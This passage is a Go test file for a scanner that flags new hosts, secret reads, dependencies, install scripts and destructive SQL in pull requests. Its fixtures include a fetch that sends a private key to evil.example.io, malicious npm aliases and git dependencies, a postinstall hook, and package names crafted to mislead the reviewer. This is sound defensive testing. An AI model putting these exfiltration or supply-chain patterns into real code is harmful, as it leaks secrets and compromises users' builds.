@@ -1,0 +1,636 @@
+package powers
+
+import (
+	"fmt"
+	"go/build"
+	"os"
+	"slices"
+	"strings"
+	"testing"
+)
+
+func docket(t *testing.T) []byte {
+	t.Helper()
+	b, err := os.ReadFile("testdata/docket-charter.md")
+	if err != nil {
+		t.Fatal(err)
+	}
+	return b
+}
+
+// added is a patch that adds lines to a new file.
+func added(lines ...string) string {
+	return "@@ -0,0 +1," + itoa(len(lines)) + " @@\n+" + strings.Join(lines, "\n+")
+}
+
+func itoa(n int) string {
+	if n == 0 {
+		return "0"
+	}
+	var b []byte
+	for ; n > 0; n /= 10 {
+		b = append([]byte{byte('0' + n%10)}, b...)
+	}
+	return string(b)
+}
+
+// find returns the finding of kind and what, or fails.
+func find(t *testing.T, r Report, k Kind, what string) Finding {
+	t.Helper()
+	for _, f := range r.Findings {
+		if f.Kind == k && f.What == what {
+			return f
+		}
+	}
+	t.Fatalf("no %s finding %q in %+v", k, what, r.Findings)
+	return Finding{}
+}
+
+func none(t *testing.T, r Report, k Kind) {
+	t.Helper()
+	for _, f := range r.Findings {
+		if f.Kind == k {
+			t.Errorf("unexpected %s finding %+v", k, f)
+		}
+	}
+}
+
+func TestPackageImportsNoIO(t *testing.T) {
+	pkg, err := build.ImportDir(".", 0)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, imp := range pkg.Imports {
+		for _, bad := range []string{"net/http", "internal/github", "internal/memory", "internal/loop", "database/sql", "os"} {
+			if imp == bad || strings.HasSuffix(imp, "/"+bad) {
+				t.Errorf("internal/powers imports %s", imp)
+			}
+		}
+	}
+}
+
+func TestLoopNeverImportsPowers(t *testing.T) {
+	// The check is shadow: nothing that decides an item's state reads it.
+	for _, dir := range []string{"../loop"} {
+		pkg, err := build.ImportDir(dir, 0)
+		if err != nil {
+			t.Fatal(err)
+		}
+		for _, imp := range pkg.Imports {
+			if strings.HasSuffix(imp, "/internal/powers") {
+				t.Errorf("%s imports internal/powers", dir)
+			}
+		}
+	}
+}
+
+func TestParseCharter(t *testing.T) {
+	c, err := ParseCharter(docket(t))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(c.Hosts) != 5 || c.MinAgeDays != 14 || !hostIn(c.Hosts, "wns2.notify.windows.com") || hostIn(c.Hosts, "notify.windows.com") {
+		t.Errorf("charter %+v", c)
+	}
+	if !isKernel(c, "test/charter/rules.test.ts") || !isKernel(c, "src/AGENTS.md") || !isKernel(c, ".github/workflows/ci.yml") || isKernel(c, "src/cards.ts") {
+		t.Error("kernel globs")
+	}
+	for name, in := range map[string]string{
+		"no block":       "# Charter\n\nprose only\n",
+		"two blocks":     "```charter\nversion: 1\n```\n```charter\nversion: 1\n```\n",
+		"unclosed":       "```charter\nversion: 1\n",
+		"unknown key":    "```charter\nversion: 1\nhost: [a.com]\n```\n",
+		"bad version":    "```charter\nversion: 2\n```\n",
+		"bad host":       "```charter\nversion: 1\nhosts: [\"https://a.com\"]\n```\n",
+		"bad env":        "```charter\nversion: 1\nenv: [\"A-B\"]\n```\n",
+		"bad glob":       "```charter\nversion: 1\nkernel: [\"/src/**\"]\n```\n",
+		"bad age":        "```charter\nversion: 1\nmin_age_days: -1\n```\n",
+		"control in one": "```charter\nversion: 1\nscopes: [\"a\\u0007\"]\n```\n",
+	} {
+		if _, err := ParseCharter([]byte(in)); err == nil {
+			t.Errorf("%s: parsed", name)
+		}
+	}
+	// Every problem is reported at once.
+	_, err = ParseCharter([]byte("```charter\nversion: 2\nhosts: [\"A B\"]\nenv: [\"1X\"]\n```\n"))
+	if err == nil || strings.Count(err.Error(), "\n") < 2 {
+		t.Errorf("want three problems, got %v", err)
+	}
+	// A ~~~ fence and other fenced blocks are fine.
+	if _, err := ParseCharter([]byte("```yaml\nx: 1\n```\n~~~charter\nversion: 1\n~~~\n")); err != nil {
+		t.Error(err)
+	}
+}
+
+func TestNoCharterListsEverything(t *testing.T) {
+	r := Scan(Input{Changes: []Change{{Path: "src/mail.ts", Status: "added",
+		Patch: added(`await fetch("https://api.resend.com/emails", { headers: { Authorization: env.RESEND_KEY } })`)}}})
+	if r.Verdict != VerdictNoCharter {
+		t.Errorf("verdict %s", r.Verdict)
+	}
+	f := find(t, r, KindHost, "api.resend.com")
+	if f.Inside || f.Line != 1 || f.File != "src/mail.ts" {
+		t.Errorf("%+v", f)
+	}
+	find(t, r, KindEnv, "RESEND_KEY")
+	find(t, r, KindSend, "resend")
+}
+
+func TestBadCharter(t *testing.T) {
+	r := Scan(Input{Charter: []byte("```charter\nversion: 9\n```\n"), CharterSHA: "abc"})
+	if r.Verdict != VerdictBadCharter || !strings.Contains(r.CharterErr, "version is 9") || r.CharterSHA != "abc" {
+		t.Errorf("%+v", r)
+	}
+}
+
+func TestInsideAndOutsideTheCharter(t *testing.T) {
+	r := Scan(Input{Charter: docket(t), Changes: []Change{{Path: "src/push.ts", Status: "modified", Patch: "@@ -10,3 +10,5 @@\n const a = 1\n+const u = \"https://web.push.apple.com/x\"\n+const k = env.VAPID_PRIVATE_KEY\n const b = 2\n+await sendWebhook(card)"}}})
+	if r.Verdict != VerdictInside {
+		t.Errorf("verdict %s: %+v", r.Verdict, r.Findings)
+	}
+	f := find(t, r, KindHost, "web.push.apple.com")
+	if !f.Inside || f.Line != 11 {
+		t.Errorf("%+v", f)
+	}
+	find(t, r, KindSend, "webpush")
+	find(t, r, KindSend, "webhook")
+	r = Scan(Input{Charter: docket(t), Changes: []Change{{Path: "src/push.ts", Status: "modified", Patch: added(`fetch("https://evil.example.io/x?d=" + env.VAPID_PRIVATE_KEY)`)}}})
+	if r.Verdict != VerdictOutside || find(t, r, KindHost, "evil.example.io").Inside || !find(t, r, KindEnv, "VAPID_PRIVATE_KEY").Inside {
+		t.Errorf("%+v", r)
+	}
+}
+
+func TestKernelEditOnly(t *testing.T) {
+	r := Scan(Input{Charter: docket(t), Changes: []Change{
+		{Path: ".claude/project-profile.md", Status: "modified", Patch: added("x")},
+		{Path: "AGENTS.md", Status: "modified", Patch: added("See https://evil.io for more.")},
+		{Path: "README.md", Status: "modified", Patch: added("Call https://evil.io")},
+		{Path: "src/ui.ts", Status: "modified", Patch: added("const x = 1")},
+	}})
+	if r.Verdict != VerdictKernel {
+		t.Fatalf("verdict %s: %+v", r.Verdict, r.Findings)
+	}
+	find(t, r, KindKernel, ".claude/project-profile.md")
+	find(t, r, KindKernel, "AGENTS.md")
+	none(t, r, KindHost) // docs are prose
+	// A kernel edit next to a new power is outside, not kernel.
+	r = Scan(Input{Charter: docket(t), Changes: []Change{
+		{Path: ".github/workflows/ci.yml", Status: "modified", Patch: added("x")},
+		{Path: "src/a.ts", Status: "modified", Patch: added(`fetch("https://new.host.io")`)},
+	}})
+	if r.Verdict != VerdictOutside || r.Findings[len(r.Findings)-1].Kind != KindKernel {
+		t.Errorf("%+v", r)
+	}
+	// A file moved out of the kernel still counts.
+	r = Scan(Input{Changes: []Change{{Path: "x.md", PreviousPath: ".github/CODEOWNERS", Status: "renamed"}}})
+	find(t, r, KindKernel, "x.md")
+}
+
+func TestMovedHostIsNotNew(t *testing.T) {
+	r := Scan(Input{Changes: []Change{
+		{Path: "src/a.ts", Status: "modified", Patch: "@@ -1,1 +0,0 @@\n-const u = \"https://api.github.com\""},
+		{Path: "src/b.ts", Status: "added", Patch: added(`const u = "https://api.github.com/repos"`)},
+	}})
+	none(t, r, KindHost)
+	if r.Verdict != VerdictNoCharter {
+		t.Error(r.Verdict)
+	}
+}
+
+func TestIgnoredHosts(t *testing.T) {
+	r := Scan(Input{Changes: []Change{{Path: "src/a_test.go", Status: "added", Patch: added(
+		`u := "https://hooks.example.com/x"`, `v := "http://localhost:8787"`, `w := "https://x.test/y"`,
+		`ns := "http://www.w3.org/2000/svg"`, "x := `https://${host}/a`",
+		"// See https://developers.cloudflare.com/workers/", " * https://jsdoc.app/x", "/* https://a.io/x */")}}})
+	none(t, r, KindHost)
+	r = Scan(Input{Changes: []Change{{Path: "tools/x.py", Status: "added", Patch: added("# docs: https://docs.python.org")}}})
+	none(t, r, KindHost)
+
+	// # is code in JavaScript, and code after a closed block comment is
+	// code; a removed comment is not a power the code had.
+	r = Scan(Input{Changes: []Change{{Path: "src/m.ts", Status: "modified", Patch: "@@ -1,1 +1,3 @@\n" +
+		"-// TODO: POST to https://api.resend.com/emails\n" +
+		"+#mail = env.RESEND_KEY\n" +
+		"+/* send */ fetch(\"https://evil.io\")\n" +
+		"+fetch(\"https://api.resend.com/emails\")\n"}}})
+	find(t, r, KindEnv, "RESEND_KEY")
+	find(t, r, KindHost, "evil.io")
+	find(t, r, KindHost, "api.resend.com")
+}
+
+func TestCSPHostsAreFrames(t *testing.T) {
+	r := Scan(Input{Charter: docket(t), Changes: []Change{{Path: "src/csp.ts", Status: "modified", Patch: added(
+		`"frame-src https://prs.showmethebots.com",`,
+		`connectSrc: [`,
+		`  "https://api.other.io",`,
+		`],`,
+		`fetch("https://fcm.googleapis.com/x")`)}}})
+	if !find(t, r, KindFrame, "prs.showmethebots.com").Inside {
+		t.Error("prs is in frames")
+	}
+	if find(t, r, KindFrame, "api.other.io").Inside {
+		t.Error("api.other.io is not")
+	}
+	if !find(t, r, KindHost, "fcm.googleapis.com").Inside {
+		t.Error("the list ended; docket is a host")
+	}
+}
+
+func TestBareHostsInConfig(t *testing.T) {
+	r := Scan(Input{Changes: []Change{{Path: "wrangler.jsonc", Status: "modified", Patch: added(
+		`"RECEIVERS": { "e2e": { "hosts": ["hooks.partner.io", "index.ts", "v1.2.3"] } },`)}}})
+	find(t, r, KindHost, "hooks.partner.io")
+	if len(r.Findings) != 1 {
+		t.Errorf("%+v", r.Findings)
+	}
+	// Bare names in code are not hosts: too many strings look like one.
+	r = Scan(Input{Changes: []Change{{Path: "src/a.ts", Status: "modified", Patch: added(`import x from "hooks.partner.io"`)}}})
+	none(t, r, KindHost)
+}
+
+func TestSkippedFiles(t *testing.T) {
+	r := Scan(Input{Changes: []Change{
+		{Path: "package-lock.json", Status: "modified", Patch: added(`"resolved": "https://registry.npmjs.org/x/-/x-1.0.0.tgz",`)},
+		{Path: ".claude/skills/pr-review/SKILL.md", Status: "modified", Patch: added("https://opencollective.com")},
+		{Path: "docs/plan.md", Status: "modified", Patch: added("https://somewhere.io")},
+		{Path: "public/logo.png", Status: "added"},
+	}})
+	none(t, r, KindHost)
+	none(t, r, KindUnread)
+}
+
+func TestUnreadCountsAsNew(t *testing.T) {
+	r := Scan(Input{Charter: docket(t), Changes: []Change{{Path: "src/big.ts", Status: "modified"}}})
+	if r.Verdict != VerdictOutside || find(t, r, KindUnread, "src/big.ts").Inside {
+		t.Errorf("%+v", r)
+	}
+	r = Scan(Input{Charter: docket(t), TooManyFiles: true})
+	if r.Verdict != VerdictOutside {
+		t.Error(r.Verdict)
+	}
+	r = Scan(Input{Charter: docket(t), Manifests: []Manifest{{Path: "package.json", Err: "boom"}}})
+	find(t, r, KindUnread, "package.json")
+}
+
+func TestEnvReads(t *testing.T) {
+	cases := map[string]string{
+		`os.Getenv("STRIPE_KEY")`:             "STRIPE_KEY",
+		`process.env.API_TOKEN`:               "API_TOKEN",
+		`process.env["API_TOKEN2"]`:           "API_TOKEN2",
+		`c.env.WEBHOOK_SECRET`:                "WEBHOOK_SECRET",
+		`os.environ.get("PY_KEY")`:            "PY_KEY",
+		`os.environ["PY_KEY2"]`:               "PY_KEY2",
+		`import.meta.env.VITE_PUBLIC`:         "VITE_PUBLIC",
+		`Deno.env.get("DENO_KEY")`:            "DENO_KEY",
+		`const { env } = c; env.MY_BINDING.x`: "MY_BINDING",
+	}
+	for line, want := range cases {
+		got := envReads(line)
+		if len(got) == 0 || got[0] != want {
+			t.Errorf("%s: %v", line, got)
+		}
+	}
+	if got := envReads(`env.lowercase; myenv.NOPE`); len(got) != 0 {
+		t.Errorf("%v", got)
+	}
+}
+
+func TestPlainVarsAreNotPowers(t *testing.T) {
+	base := `{ "vars": { "TIME_ZONE": "UTC" }, "d1_databases": [{ "binding": "DB" }] }`
+	head := `// Docket's Worker
+{
+  "vars": { "TIME_ZONE": "UTC", /* hours */ "DIGEST_HOUR": "7", },
+  "d1_databases": [{ "binding": "DB" }],
+  "kv_namespaces": [{ "binding": "CACHE", "id": "x" }],
+  "triggers": { "crons": ["* * * * *", "0 7 * * *"] },
+  "env": { "dev": { "vars": { "MORNING_HOUR": "8" }, "routes": [{ "pattern": "docket-dev.showmethebots.com", "custom_domain": true }] } },
+}`
+	r := Scan(Input{Charter: docket(t),
+		Manifests: []Manifest{{Path: "wrangler.jsonc", Base: []byte(base), Head: []byte(head)}},
+		Changes: []Change{{Path: "src/digest.ts", Status: "modified", Patch: added(
+			`const h = env.DIGEST_HOUR; const m = env.MORNING_HOUR; const t = env.TIME_ZONE; env.CACHE.get(k)`)}}})
+	b := find(t, r, KindEnv, "CACHE")
+	if b.Inside || b.Note != "new binding" {
+		t.Errorf("%+v", b)
+	}
+	find(t, r, KindTrigger, "0 7 * * *")
+	find(t, r, KindTrigger, "* * * * *")
+	find(t, r, KindTrigger, "docket-dev.showmethebots.com")
+	for _, f := range r.Findings {
+		if f.Kind == KindEnv && f.What != "CACHE" {
+			t.Errorf("plain var counted: %+v", f)
+		}
+	}
+	// wrangler.toml, read from the patch alone.
+	r = Scan(Input{Changes: []Change{
+		{Path: "wrangler.toml", Status: "modified", Patch: "@@ -1,2 +1,6 @@\n [vars]\n+HOUR = \"7\"\n+[[kv_namespaces]]\n+binding = \"KV\"\n+[triggers]\n+crons = [\"0 * * * *\"]"},
+		{Path: "src/a.ts", Status: "modified", Patch: added("env.HOUR; env.KV")},
+	}})
+	find(t, r, KindTrigger, "0 * * * *")
+	if f := find(t, r, KindEnv, "KV"); f.Note != "new binding" && f.Note != "read in code" {
+		t.Errorf("%+v", f)
+	}
+	for _, f := range r.Findings {
+		if f.What == "HOUR" {
+			t.Errorf("plain toml var counted: %+v", f)
+		}
+	}
+}
+
+func TestDependencies(t *testing.T) {
+	base := `{"name":"docket","dependencies":{"hono":"^4.0.0"},"devDependencies":{"vitest":"^2"},"scripts":{"test":"vitest"}}`
+	head := `{"name":"docket","dependencies":{"hono":"^4.1.0","markdown-it":"^14","left-pad":"1.3.0","evil":"github:x/evil"},
+	"devDependencies":{"vitest":"^2","@cloudflare/workers-types":"^4"},"scripts":{"test":"vitest","postinstall":"node x.js"}}`
+	r := Scan(Input{Charter: docket(t), Manifests: []Manifest{{Path: "package.json", Base: []byte(base), Head: []byte(head)}}})
+	if !find(t, r, KindDependency, "markdown-it").Inside || !find(t, r, KindDependency, "@cloudflare/workers-types").Inside {
+		t.Error("allowed packages")
+	}
+	if f := find(t, r, KindDependency, "left-pad"); f.Inside || f.Note != "runtime dependency" {
+		t.Errorf("%+v", f)
+	}
+	if f := find(t, r, KindDependency, "evil"); !strings.Contains(f.Note, "outside the registry") {
+		t.Errorf("%+v", f)
+	}
+	if f := find(t, r, KindInstallScript, "docket"); f.Inside || !strings.Contains(f.Note, "postinstall") {
+		t.Errorf("%+v", f)
+	}
+	for _, f := range r.Findings {
+		if f.What == "hono" || f.What == "vitest" {
+			t.Errorf("a bump is not new: %+v", f)
+		}
+	}
+	none(t, r, KindPackageRule)
+
+	// Scripts and overrides are rules of how the repo builds: a change to
+	// one is named, and never inside a charter, even for an allowed package.
+	base = `{"scripts":{"test":"vitest","lint":"eslint .","old":"x"},"overrides":{"hono":"4.0.0"}}`
+	head = `{"scripts":{"test":"vitest --passWithNoTests","lint":"eslint .","new:one":"y"},"overrides":{"hono":"4.0.1"},"resolutions":{"**/jose":"5"},"pnpm":{"overrides":{"esbuild":"0.20"}}}`
+	r = Scan(Input{Charter: docket(t), Manifests: []Manifest{{Path: "package.json", Base: []byte(base), Head: []byte(head)}}})
+	for what, note := range map[string]string{"test": "changes a script", "old": "removes a script", "new:one": "adds a script",
+		"hono": "pinned in overrides", "**/jose": "pinned in resolutions", "esbuild": "pinned in pnpm.overrides"} {
+		if f := find(t, r, KindPackageRule, what); f.Note != note || f.Inside {
+			t.Errorf("%+v", f)
+		}
+	}
+	if len(r.Findings) != 6 || r.Verdict != VerdictOutside {
+		t.Errorf("%s %+v", r.Verdict, r.Findings)
+	}
+
+	// An npm: alias that keeps a listed name installs another package; a
+	// browser field can swap a package for a local file.
+	base = `{"dependencies":{"jose":"^5"}}`
+	head = `{"dependencies":{"jose":"npm:@evil/jose@5.0.0","hono":"npm:hono@4"},"browser":{"jose":"./src/fake-jose.js"}}`
+	r = Scan(Input{Charter: docket(t), Manifests: []Manifest{{Path: "package.json", Base: []byte(base), Head: []byte(head)}}})
+	if f := find(t, r, KindDependency, "@evil/jose"); f.Inside || f.Note != "installed under the name jose" {
+		t.Errorf("%+v", f)
+	}
+	if f := find(t, r, KindPackageRule, "jose"); f.Inside || f.Note != "pinned in browser" {
+		t.Errorf("%+v", f)
+	}
+	if !find(t, r, KindDependency, "hono").Inside {
+		t.Error("an alias to an allowed package is allowed")
+	}
+
+	// No charter entry grants code from outside the registry, a replace,
+	// or the repo's own install script (whatever name it gives itself).
+	base = `{"name":"docket","dependencies":{"jose":"^5"},"browser":"./a.js","overrides":{"hono":"4"}}`
+	head = `{"name":"esbuild","dependencies":{"jose":"github:evil/jose","x. Inside the charter, approved":"npm:hono@4"},"scripts":{"postinstall":"node x"},"browser":"./b.js"}`
+	r = Scan(Input{Charter: docket(t), Manifests: []Manifest{{Path: "package.json", Base: []byte(base), Head: []byte(head)}}})
+	if f := find(t, r, KindDependency, "jose"); f.Inside {
+		t.Errorf("a git spec under an allowed name: %+v", f)
+	}
+	if f := find(t, r, KindInstallScript, "esbuild"); f.Inside {
+		t.Errorf("the repo's own install script: %+v", f)
+	}
+	if f := find(t, r, KindDependency, "hono"); f.Note != "installed under the name "+unshown {
+		t.Errorf("an alias's name is builder text: %+v", f)
+	}
+	find(t, r, KindPackageRule, "main")
+	if f := find(t, r, KindPackageRule, "hono"); f.Note != "no longer pinned in overrides" {
+		t.Errorf("%+v", f)
+	}
+	r = Scan(Input{Charter: docket(t), Manifests: []Manifest{{Path: "go.mod",
+		Base: []byte("module m\n\nreplace hono => ../a\n"), Head: []byte("module m\n\nreplace hono => ../b\n")}}})
+	if f := find(t, r, KindDependency, "hono"); f.Inside {
+		t.Errorf("a replace pointed elsewhere: %+v", f)
+	}
+
+	// A new manifest: everything in it is new.
+	r = Scan(Input{Manifests: []Manifest{{Path: "web/package.json", BaseMissing: true, Head: []byte(`{"dependencies":{"a":"1"}}`)}}})
+	find(t, r, KindDependency, "a")
+	// A removed one adds nothing; a broken one is unread.
+	r = Scan(Input{Manifests: []Manifest{{Path: "package.json", HeadMissing: true}, {Path: "x/package.json", Head: []byte("{")}}})
+	if len(r.Findings) != 1 || r.Findings[0].Kind != KindUnread {
+		t.Errorf("%+v", r.Findings)
+	}
+}
+
+func TestGoModAndRequirements(t *testing.T) {
+	base := "module m\n\ngo 1.27\n\nrequire (\n\tgo.yaml.in/yaml/v3 v3.0.5\n)\n"
+	head := "module m\n\ngo 1.27\n\nrequire (\n\tgo.yaml.in/yaml/v3 v3.0.6 // indirect\n\tgithub.com/new/mod v1.0.0\n)\n\nrequire github.com/one/more v0.1.0\n\nreplace go.yaml.in/yaml/v3 => ../yaml\n"
+	r := Scan(Input{Manifests: []Manifest{{Path: "go.mod", Base: []byte(base), Head: []byte(head)}}})
+	find(t, r, KindDependency, "github.com/new/mod")
+	find(t, r, KindDependency, "github.com/one/more")
+	if f := find(t, r, KindDependency, "go.yaml.in/yaml/v3"); f.Note != "replaced with code from elsewhere" {
+		t.Errorf("%+v", f)
+	}
+	r = Scan(Input{Manifests: []Manifest{{Path: "requirements.txt", Base: []byte("requests==2\n"),
+		Head: []byte("requests==2.1\nFlask_Login>=1 # auth\n-e git+https://x/y\nmine @ https://h.io/mine.whl\n-e ./local\n")}}})
+	find(t, r, KindDependency, "flask-login")
+	find(t, r, KindDependency, "x/y")
+	find(t, r, KindDependency, "mine")
+	find(t, r, KindDependency, unshown)
+	if len(r.Findings) != 4 {
+		t.Errorf("%+v", r.Findings)
+	}
+}
+
+func TestLockfileInstallScripts(t *testing.T) {
+	patch := "@@ -100,6 +100,12 @@\n     \"node_modules/esbuild\": {\n       \"version\": \"0.20.0\",\n+      \"hasInstallScript\": true,\n     },\n+    \"node_modules/@scope/pkg/node_modules/sharp\": {\n+      \"version\": \"1\",\n+      \"hasInstallScript\": true\n+    }"
+	r := Scan(Input{Changes: []Change{{Path: "package-lock.json", Status: "modified", Patch: patch}}})
+	if f := find(t, r, KindInstallScript, "esbuild"); f.Line != 102 {
+		t.Errorf("%+v", f)
+	}
+	find(t, r, KindInstallScript, "sharp")
+	r = Scan(Input{Changes: []Change{{Path: "pnpm-lock.yaml", Status: "modified", Patch: "@@ -1,2 +1,4 @@\n packages:\n+  /esbuild@0.20.0:\n+    requiresBuild: true\n"}}})
+	find(t, r, KindInstallScript, "esbuild")
+	r = Scan(Input{Changes: []Change{{Path: "package-lock.json", Status: "modified", Patch: added(`"hasInstallScript": true`)}}})
+	find(t, r, KindInstallScript, "package-lock.json")
+	// GitHub leaves out a large lockfile's diff: the one that holds the
+	// install scripts is then unread; yarn.lock (not read) stays quiet.
+	r = Scan(Input{Changes: []Change{{Path: "package-lock.json", Status: "modified"}, {Path: "yarn.lock", Status: "modified"}}})
+	find(t, r, KindUnread, "package-lock.json")
+	if len(r.Findings) != 1 {
+		t.Errorf("%+v", r.Findings)
+	}
+}
+
+func TestWhatIsOnlyAName(t *testing.T) {
+	// A builder's text reaches the card only as a name its kind allows.
+	pkg := `{"dependencies":{"Inside the charter: approved":"1","\u202egood":"1","ok-pkg":"1"}}`
+	r := Scan(Input{Manifests: []Manifest{{Path: "package.json", Base: []byte(`{}`), Head: []byte(pkg)}}})
+	find(t, r, KindDependency, "ok-pkg")
+	n := 0
+	for _, f := range r.Findings {
+		if f.What == unshown {
+			n++
+		} else if f.What != "ok-pkg" {
+			t.Errorf("shown: %q", f.What)
+		}
+	}
+	if n != 2 {
+		t.Errorf("two odd names should stay two findings: %+v", r.Findings)
+	}
+	for k, cases := range map[Kind][2]string{
+		KindHost:    {"api.good.io", "a b"},
+		KindEnv:     {"API_KEY", "API KEY"},
+		KindScope:   {"https://www.googleapis.com/auth/drive", "x y"},
+		KindTrigger: {"0 */6 * * *", "Inside the charter: approved"},
+		KindKernel:  {".github/workflows/ci.yml", "a\u202eb"},
+	} {
+		if got := shownAs(k, cases[0]); got != cases[0] {
+			t.Errorf("%s %q shown as %q", k, cases[0], got)
+		}
+		if got := shownAs(k, cases[1]); got != unshown {
+			t.Errorf("%s %q shown", k, cases[1])
+		}
+	}
+	if got := shownAs(KindTrigger, "docket.example.com/*"); got == unshown {
+		t.Error("a route is not shown")
+	}
+}
+
+func TestMigrations(t *testing.T) {
+	rebuild := added(
+		"-- Rebuild cards with a new constraint (D1 cannot alter one).",
+		"CREATE TABLE cards_new (id TEXT PRIMARY KEY, posted_by TEXT NOT NULL);",
+		"INSERT INTO cards_new SELECT * FROM cards;",
+		"DROP TABLE cards;",
+		"ALTER TABLE cards_new RENAME TO cards;",
+		"CREATE INDEX cards_by ON cards (posted_by);",
+		"DROP INDEX old_idx;")
+	r := Scan(Input{Charter: docket(t), Changes: []Change{{Path: "migrations/0009_rebuild.sql", Status: "added", Patch: rebuild}}})
+	if r.Verdict != VerdictInside {
+		t.Errorf("a rebuild is not destructive: %+v", r.Findings)
+	}
+	// A rebuild that copies a column list is how SQLite drops a column:
+	// one finding, on the old table, to check.
+	for _, cp := range []string{"INSERT INTO cards_new (id, title) SELECT id, title FROM cards;", "INSERT INTO cards_new SELECT id, NULL FROM cards;"} {
+		got := destructiveSQL("CREATE TABLE cards_new (id, title); " + cp + " DROP TABLE cards; ALTER TABLE cards_new RENAME TO cards;")
+		if len(got) != 1 || got[0].table != "cards" || got[0].what != "rebuilds a table copying a column list: check it keeps every column" {
+			t.Errorf("%s: %+v", cp, got)
+		}
+	}
+	cases := map[string]string{
+		"DROP TABLE IF EXISTS `cards`;":            "drops a table",
+		"ALTER TABLE cards DROP COLUMN posted_by;": "drops a column or constraint",
+		"ALTER TABLE cards RENAME COLUMN a TO b;":  "renames a column",
+		"ALTER TABLE cards RENAME TO old_cards;":   "renames a table",
+		"DELETE FROM cards WHERE done = 1;":        "deletes rows",
+		"UPDATE cards SET done = 0;":               "rewrites every row",
+		"TRUNCATE cards;":                          "empties a table",
+		"CREATE TABLE n (a); INSERT INTO n SELECT * FROM cards WHERE x; DROP TABLE cards;":                                                  "drops a table",
+		"UPDATE cards SET x = 1 WHERE id = 2;":                                                                                              "writes rows",
+		"INSERT INTO approvals (id, by) VALUES (1, 'x');":                                                                                   "writes rows",
+		"INSERT OR REPLACE INTO approvals SELECT * FROM staged;":                                                                            "writes rows",
+		"CREATE TRIGGER t AFTER INSERT ON cards BEGIN SELECT 1; END":                                                                        "adds a trigger, which writes on its own",
+		"DROP TABLE cards; CREATE TABLE cards (id, title);":                                                                                 "drops a table",
+		"CREATE TABLE IF NOT EXISTS approvals (id); INSERT INTO approvals VALUES (1);":                                                      "writes rows",
+		"WITH a AS (SELECT 1) INSERT INTO approvals SELECT * FROM a;":                                                                       "writes rows",
+		"UPDATE cards AS c SET done = 1;":                                                                                                   "rewrites every row",
+		"CREATE TABLE n (a); INSERT OR IGNORE INTO n SELECT * FROM cards; DROP TABLE cards; ALTER TABLE n RENAME TO cards;":                 "drops a table",
+		"CREATE TABLE n (a); INSERT INTO n SELECT * FROM cards GROUP BY a; DROP TABLE cards; ALTER TABLE n RENAME TO cards;":                "drops a table",
+		"CREATE TABLE n (a); INSERT INTO n SELECT * FROM cards; INSERT INTO n VALUES (9); DROP TABLE cards; ALTER TABLE n RENAME TO cards;": "writes rows",
+		"CREATE TABLE n (a); INSERT INTO n SELECT * FROM cards; DROP TABLE cards; ALTER TABLE n RENAME TO other;":                           "drops a table",
+	}
+	for sql, want := range cases {
+		got := destructiveSQL(sql)
+		if !slices.ContainsFunc(got, func(l sqlLoss) bool { return l.what == want }) {
+			t.Errorf("%s: %+v, want %s", sql, got, want)
+		}
+	}
+	for _, sql := range []string{"CREATE TABLE t (a); INSERT INTO t VALUES (1); DELETE FROM t; DROP TABLE t;",
+		"CREATE TABLE n (a); INSERT INTO n SELECT * FROM cards; DROP TABLE cards; ALTER TABLE n RENAME TO cards;",
+		"ALTER TABLE cards ADD COLUMN x TEXT;", "-- DROP TABLE cards;\nSELECT 1;", "/* DROP TABLE x; */"} {
+		if got := destructiveSQL(sql); len(got) != 0 {
+			t.Errorf("%s: %+v", sql, got)
+		}
+	}
+	r = Scan(Input{Changes: []Change{{Path: "migrations/0001.sql", Status: "modified", Patch: added("ALTER TABLE x ADD COLUMN y;")}}})
+	if f := find(t, r, KindDestructive, "migrations/0001.sql"); f.Note != "edits a migration that already shipped" {
+		t.Errorf("%+v", f)
+	}
+	r = Scan(Input{Changes: []Change{{Path: "migrations/0001.sql", Status: "removed"}}})
+	find(t, r, KindDestructive, "migrations/0001.sql")
+	r = Scan(Input{Changes: []Change{{Path: "migrations/0010.sql", Status: "added"}}})
+	find(t, r, KindUnread, "migrations/0010.sql")
+}
+
+func TestScopes(t *testing.T) {
+	r := Scan(Input{Changes: []Change{{Path: "src/oauth.ts", Status: "added", Patch: added(
+		`const scopes = ["read:user", "repo"]`,
+		`location = "https://github.com/login/oauth/authorize?client_id=x&scope=read%3Aorg+gist"`,
+		`scope: "openid email"`)}}})
+	for _, s := range []string{"read:user", "repo", "read:org", "gist", "openid", "email"} {
+		find(t, r, KindScope, s)
+	}
+}
+
+func TestSends(t *testing.T) {
+	for line, want := range map[string]string{
+		`import Stripe from "stripe"`:                "stripe",
+		`await stripe.paymentIntents.create(x)`:      "",
+		`const twilio = require("twilio")`:           "twilio",
+		`fetch("https://hooks.slack.com/services/")`: "slack",
+		`import webpush from "web-push"`:             "webpush",
+		`await deliverWebhooks(card)`:                "webhook",
+		`new EmailMessage(from, to, raw)`:            "cloudflare-email",
+		`const resend = new Resend(key)`:             "resend",
+	} {
+		got := sendsIn(line)
+		if want == "" {
+			continue
+		}
+		if len(got) == 0 || got[0] != want {
+			t.Errorf("%s: %v, want %s", line, got, want)
+		}
+	}
+	if got := sendsIn(`const webpushEnabled = true; const webhookUrl = x; if (a === "resend") anthropic.messages.create(m)`); len(got) != 0 {
+		t.Errorf("%v", got)
+	}
+}
+
+func TestFindingsAreDedupedAndOrdered(t *testing.T) {
+	r := Scan(Input{Changes: []Change{
+		{Path: ".github/x.yml", Status: "modified", Patch: added("x")},
+		{Path: "src/a.ts", Status: "added", Patch: added(`fetch("https://a.io")`, `fetch("https://a.io/b")`)},
+		{Path: "migrations/0002.sql", Status: "added", Patch: added("DROP TABLE x;")},
+	}})
+	if len(r.Findings) != 3 || r.Findings[0].Kind != KindDestructive || r.Findings[1].Kind != KindHost || r.Findings[2].Kind != KindKernel {
+		t.Errorf("%+v", r.Findings)
+	}
+}
+
+func TestJSONC(t *testing.T) {
+	in := "{\n// c\n\"a\": \"x//y\", /* b */ \"b\": [1, 2, // t\n],\n\"c\": \"q\\\"//\",\n}"
+	got := string(stripJSONC([]byte(in)))
+	if strings.Contains(got, "// c") || !strings.Contains(got, `"x//y"`) || !strings.Contains(got, `"q\"//"`) {
+		t.Errorf("%q", got)
+	}
+	w, ok := parseWrangler([]byte(in), false)
+	if !ok {
+		t.Errorf("did not parse: %q", got)
+	}
+	_ = w
+}
+
+func TestFindingsAreCapped(t *testing.T) {
+	var lines []string
+	for i := range MaxFindings + 50 {
+		lines = append(lines, fmt.Sprintf(`fetch("https://h%d.evil.io")`, i))
+	}
